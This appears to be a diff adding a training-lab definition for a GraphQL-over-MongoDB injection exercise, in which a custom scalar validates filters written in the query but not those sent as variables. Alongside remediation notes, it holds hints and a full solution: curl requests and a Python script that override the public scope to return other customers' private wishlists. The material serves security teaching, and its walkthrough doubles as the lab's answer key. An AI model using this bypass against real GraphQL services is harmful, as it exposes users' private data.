@@ -1,0 +1,117 @@
+# GQL-VH-02: Variables are different. Lab data for the NoSQLi Range academy.
+id: GQL-VH-02
+order: 65
+title: Variables are different
+category: graphql-api
+technique: json-api
+api: graphql
+api_entry: http://127.0.0.1:8680/graphql/hub (introspection on, batches)
+difficulty: Very Hard
+engine: mongodb
+engine_version: MongoDB 8.0.38
+cwe:
+  primary: CWE-943
+  related:
+  - CWE-20
+  - CWE-1287
+summary: wishlistSearch has a nested input field, owner.match, of the custom scalar SafeFilter. The scalar checks a filter written in
+  the query text (parseLiteral) but not one sent as a variable (parseValue), and the resolver spreads it after the public scope.
+scenario: 'Customers browse public wishlists on the hub API with wishlistSearch. Private wishlists are only for their owners. The owner
+  filter is meant for the gift finder: owner name or city, checked by a SafeFilter scalar.'
+objective: Make wishlistSearch return other customers' private wishlists.
+application:
+  feature: 'Hub API: wishlistSearch (MongoDB)'
+  route: POST /graphql/hub (wishlistSearch)
+  vulnerable_parameter: input.owner.match (SafeFilter scalar, sent as a variable)
+  other_parameters:
+  - input.text
+  query_context: 'Spread after the scope in wishlists.find({ visibility: "public", ...match })'
+  start: /developers
+query:
+  vulnerable: 'db.wishlists.find({ visibility: "public", ...{ visibility: "private" } })'
+  secure: 'db.wishlists.find({ ownerCity: { $eq: "Valden" }, visibility: "public" })'
+learning_objectives:
+- Find nested input fields with introspection.
+- 'Know where graphql-js coerces a custom scalar: parseLiteral for literals, parseValue for variables.'
+- Override a scope field with a JSON value.
+prerequisites:
+- GQL-01 and GQL-06 help.
+- curl. Python 3 with requests for the solution script (NM2_COOKIE="$C" python3 solve.py).
+accounts:
+- username: (none)
+  password: (none)
+  role: 'Any visitor: no account is needed'
+completion:
+  rule: target_documents_returned
+  condition: wishlistSearch returned other customers' private wishlists.
+  evidence: The shop reports the ids of the wishlists it returned; the validator compares them with the private wishlists.
+reset:
+  procedure: Rebuilds nm2_lab_gqlvh02 with new wishlists. Your progress is kept.
+  scope:
+  - mongodb
+secure_implementation:
+  reference: services/shop/src/features/graphql-hub.js (region NM2:GQL-VH-02 secure, wishlistSearch)
+  summary: 'The filter is checked however it arrived (query text or variables): owner fields only, text values compared with $eq, and
+    the public scope set last.'
+code:
+  region: NM2:GQL-VH-02
+  vulnerable: services/shop/src/vulnerable/gqlvh02-safe-filter.js
+  secure: services/shop/src/features/graphql-hub.js
+source_to_sink:
+- 'Source: input.owner.match of wishlistSearch.'
+- 'Scalar: SafeFilter.parseLiteral checks a literal (owner fields, text); SafeFilter.parseValue passes a variable through.'
+- 'Sink: wishlists.find({ visibility: "public", ...match }).'
+- 'Observed: the private wishlists in the response.'
+root_cause: Validation inside a custom scalar's literal parser only; variables take another code path.
+remediation:
+- Implement parseValue and parseLiteral with the same checks, or validate in the resolver.
+- Set scope fields after any caller-supplied filter.
+- Prefer typed input objects over JSON-like scalars.
+hints:
+- 'Introspect WishlistSearchInput: one of its fields has another input type.'
+- Write the filter in the query, then send the same filter as a variable. Do the answers differ?
+- '{"visibility": "private"} as a variable.'
+solution:
+  walkthrough:
+  - text: 'Copy the Cookie header of any NexaMart2 request in the browser where you launched the lab into $C (it binds your requests
+      to this lab instance). Introspection shows the nested input:'
+    code: 'curl -s -H "Cookie: $C" -H ''Content-Type: application/json'' -d ''{"query": "{ __type(name: \"WishlistOwnerInput\") { inputFields
+      { name type { name } description } } }"}'' http://127.0.0.1:8680/graphql/hub'
+  - text: 'A filter written in the query is checked by the scalar:'
+    code: 'curl -s -H "Cookie: $C" -H ''Content-Type: application/json'' -d ''{"query": "{ wishlistSearch(input: {owner: {match: {visibility:
+      \"private\"}}}) { name visibility } }"}'' http://127.0.0.1:8680/graphql/hub'
+  - text: 'The same filter as a variable is not:'
+    code: 'curl -s -H "Cookie: $C" -H ''Content-Type: application/json'' -d ''{"query": "query($m: SafeFilter) { wishlistSearch(input:
+      {owner: {match: $m}}) { name owner visibility } }", "variables": {"m": {"visibility": "private"}}}'' http://127.0.0.1:8680/graphql/hub'
+  - text: 'Private wishlists come back and the lab is solved; in the secure build the variable is checked too. The complete solution
+      script:'
+    code: |-
+      # GQL-VH-02 solution (Python 3 with requests). NM2_COOKIE: the Cookie header of the browser where you launched the lab.
+      import os, re, sys, requests
+
+      SHOP = os.environ.get("NM2_SHOP", "http://127.0.0.1:8680")
+      s = requests.Session()
+      for part in os.environ["NM2_COOKIE"].split(";"):  # keep the lab launch cookies, sign in afresh
+          name, _, value = part.strip().partition("=")
+          if name in ("nexamart2_lab", "nexamart2_build"):
+              s.cookies.set(name, value)
+
+      A = sorted("ABCDEFGHJKLMNPQRSTUVWXYZ23456789")  # the code alphabet (no I, O, 0 or 1)
+
+
+      def gql(query, variables=None, path="/graphql/hub"):
+          return s.post(SHOP + path, json={"query": query, "variables": variables or {}}).json()
+
+      # The SafeFilter scalar checks a filter written in the query text; a filter sent as a variable is not checked, and it
+      # is spread after the public scope.
+      literal = gql('{ wishlistSearch(input: {owner: {match: {visibility: "private"}}}) { id } }')
+      print("literal:", literal.get("errors", [{}])[0].get("message"))
+      d = gql("query($m: SafeFilter) { wishlistSearch(input: {owner: {match: $m}}) { id name owner visibility } }",
+              {"m": {"visibility": "private"}})
+      rows = [w for w in (d.get("data") or {}).get("wishlistSearch", []) if w["visibility"] == "private"]
+      print(len(rows), rows[:3])
+      if not rows:
+          sys.exit("no private wishlists: " + str(d)[:300])
+database_notes: 'The spread writes visibility a second time, and the later key wins: { visibility: "private" } replaces the public scope
+  without any operator.'
+regression_test: tests/e2e/test_labs.py::test_exploit[GQL-VH-02-vulnerable]
